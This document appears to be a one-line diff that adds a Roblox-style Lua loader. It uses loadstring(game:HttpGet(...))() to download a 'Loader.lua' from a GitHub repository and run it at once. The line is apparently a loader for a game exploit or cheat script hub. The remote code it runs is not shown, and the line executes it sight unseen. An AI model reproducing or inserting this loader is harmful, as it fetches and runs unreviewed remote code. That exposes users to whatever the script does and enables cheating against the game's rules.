@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Hasponix/NEW-MULTIVERSAL-SCRIPT-ETTFB/refs/heads/main/Loader.lua"))()
